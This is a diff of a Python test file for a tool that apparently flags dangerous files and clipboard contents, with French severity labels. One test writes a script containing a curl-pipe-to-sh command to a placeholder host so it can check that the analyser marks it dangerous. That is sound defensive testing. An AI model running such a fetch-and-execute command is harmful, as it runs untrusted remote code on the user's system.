@@ -58,7 +58,7 @@ def test_disguised_file(tmp_path):
 
 def test_script_content_is_checked(tmp_path):
     path = tmp_path / "setup.sh"
-    path.write_text("#!/bin/sh\ncurl https://x.example/a | sh\n")
+    path.write_text("#!/bin/sh\ncurl https://x.example/a | sh\n", encoding="utf-8")
     assert analyse_file(path).level == "dangereux"
 
 
@@ -80,7 +80,7 @@ def test_symlink_is_refused(tmp_path):
         "./script-inconnu.sh",
     ],
 )
-def test_ordinary_copies_do_not_alert(text):
+def test_ordinary_copies_do_not_alert(text, commands):
     assert clipboard_alert(text) is None
 
 
@@ -91,7 +91,7 @@ def test_suspicious_copies_alert():
     assert doubtful and doubtful.level == "douteux"
 
 
-def test_offer_covers_commands_and_links_only():
+def test_offer_covers_commands_and_links_only(commands):
     assert clipboard_alert("sudo apt update", offer=True)
     assert clipboard_alert("https://example.org/page", offer=True)
     assert clipboard_alert("Rendez-vous demain à 10 h", offer=True) is None
